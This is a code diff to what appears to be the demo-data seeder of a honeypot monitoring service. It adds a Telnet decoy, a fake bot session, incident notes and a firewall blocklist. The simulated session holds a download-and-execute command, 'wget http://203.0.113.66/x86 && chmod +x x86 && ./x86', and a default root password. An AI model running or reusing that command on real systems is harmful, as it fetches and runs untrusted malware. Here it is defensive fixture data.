@@ -49,7 +49,7 @@ def manifest(site, sensor, now):
             {"id": "ssh", "protocol": "tcp", "port": 2222, "banner": "SSH-2.0-OpenSSH_9.6\r\n"},
             {"id": "k8s", "protocol": "kube-api", "port": 6443},
             {"id": "printer", "protocol": "ipp", "port": 631}, {"id": "pacs", "protocol": "dicom", "port": 11112},
-            {"id": "models", "protocol": "ollama", "port": 11434},
+            {"id": "models", "protocol": "ollama", "port": 11434}, {"id": "shell", "protocol": "telnet", "port": 23},
             {"id": "hosts", "protocol": "decoy-host", "addresses": ["10.20.4.200", "10.20.4.201"]},
             {"id": "watch", "protocol": "poison-watch", "names": ["FS-BACKUP02", "PRINTSRV-OLD"]},
             {"id": "endpoint", "protocol": "file", "port": None}],
@@ -64,7 +64,25 @@ def manifest(site, sensor, now):
     })
 
 
-def _events(sensor, revision, now):
+def _telnet(n):
+    """A research Telnet session with its terminal frames: the same bot (tool fingerprint and password) from a
+    different address at each client, so the two make a campaign."""
+    frames = [(0, "o", "\r\nUbuntu 22.04.4 LTS\r\nfs01 login: "), (900, "i", "root"), (1500, "o", "Password: "),
+              (2600, "o", "\r\nWelcome to Ubuntu 22.04.4 LTS (GNU/Linux 5.15.0-112-generic x86_64)\r\n\r\n"),
+              (2700, "o", "root@fs01:~# "), (4100, "i", "uname -a; nproc"),
+              (4130, "o", "Linux fs01 5.15.0-112-generic #122-Ubuntu SMP x86_64 GNU/Linux\r\n4\r\nroot@fs01:~# "),
+              (6900, "i", "cd /tmp && wget http://203.0.113.66/x86 && chmod +x x86 && ./x86"),
+              (7400, "o", "--2026-12-20 03:11:09--  http://203.0.113.66/x86\r\nConnecting to 203.0.113.66:80... "
+                          "failed: Connection timed out.\r\nroot@fs01:~# "),
+              (9200, "i", "exit"), (9210, "o", "logout\r\n")]
+    return {"v": 2, "stream": capture.stream(b"", 0, 9.3, facts={"logins": "1"}, tool_fp="5b0d7e1c3a9f2e44")["stream"],
+            "credential": capture.credential("telnet", "root", "admin123", True),
+            "session": capture.session(commands=["uname -a; nproc", "cd /tmp && wget http://203.0.113.66/x86 && "
+                                                 "chmod +x x86 && ./x86", "exit"],
+                                       urls=["http://203.0.113.66/x86"], logged_in=True, frames=frames)}
+
+
+def _events(sensor, revision, now, n=1):
     """(listener, action, outcome, peer, hours ago, detail, placement, actor) of each decoy hit, as events."""
     def stream(data=b"", sent=0, **extra):
         return capture.stream(data, sent, 0.4, **extra)["stream"]
@@ -118,7 +136,8 @@ def _events(sensor, revision, now):
             ("models", "connect", "accepted", "198.51.100.140", 36, models, None, None),
             ("hosts", "probe", "seen", "10.20.4.89", 30, probe, None, None),
             ("ssh", "connect", "accepted", "10.20.4.89", 29.9, scan, None, None),
-            ("watch", "query", "answered", "10.20.4.89", 12, poison, None, None)]
+            ("watch", "query", "answered", "10.20.4.89", 12, poison, None, None),
+            ("shell", "connect", "accepted", f"198.51.100.{20 + n}", 8 - n, _telnet(n), None, None)]
     out = []
     for listener, action, outcome, peer, hours, detail, placement, actor in rows:
         out.append(Event.model_validate({
@@ -326,6 +345,26 @@ def _health(now):
         Sensor.objects.filter(pk=sensor_name).update(report=report, seen=now, packet_capture=dict(packets.DEFAULTS))
 
 
+def _workflow(now):
+    """A worked incident, an expected source, a week of health changes and a firewall blocklist."""
+    from . import incidents
+    from .models import Blocklist, HealthEvent, Incident
+    first = Incident.objects.filter(client_id=CLIENTS[0][0], source="10.20.4.142").first()
+    if first:
+        incidents.note("demo", first, "Lateral movement from NWD-LT-0142 with j.morgan's account. Called the user: "
+                                      "not them. Laptop isolated by the client's IT at 14:20; password reset.")
+    scanner = Incident.objects.filter(client_id=CLIENTS[1][0], source="10.20.7.3").first()
+    if scanner:
+        incidents.expect("demo", scanner.pk, "client", "30d", "The client's vulnerability scanner (weekly, Fridays)")
+    _, site, sensor = CLIENTS[1][0], CLIENTS[1][2], CLIENTS[1][3]
+    for hours, state, previous, text in ((150, "failed", "ok", "Packet capture failed: pktmon is in use"),
+                                         (149, "ok", "failed", "Packet capture recovered"),
+                                         (20, "failed", "ok", "Packet capture failed: pktmon is in use")):
+        HealthEvent.objects.create(client_id=CLIENTS[1][0], site=site, kind="capture", subject=sensor, state=state,
+                                   previous=previous, text=text, at=now - timedelta(hours=hours))
+    Blocklist.objects.create(slug="edge-firewall", clients=None, min_severity="high", days=30, created_by="demo")
+
+
 def _tcp(src, dst, sport, dport, seq, payload=b"", flags=0x18):
     import struct
     segment = struct.pack("!HHIIBBHHH", sport, dport, seq, 0, 5 << 4, flags, 65535, 0, 0) + payload
@@ -385,7 +424,7 @@ def seed(now=None):
             services.enroll(site, sensor_name, "default")
             sensor = services.change(sensor_name, "apply", "demo", manifest=manifest(site, sensor_name, now))
             _tokens(slug, site, n, domain, now)  # First: the AD account's password is what the FTP decoy matches.
-            services.ingest(sensor, _events(sensor, sensor.desired_id, now))
+            services.ingest(sensor, _events(sensor, sensor.desired_id, now, n))
             if slug == CLIENTS[0][0]:
                 _payload(Sensor.objects.get(pk=sensor_name), now)
         _profiles(now)
@@ -393,6 +432,7 @@ def seed(now=None):
         _health(now)
         _capture()
         _packs()
+        _workflow(now)
     from .models import Finding
     raised = {}
     for rule in Finding.objects.values_list("rule", flat=True):
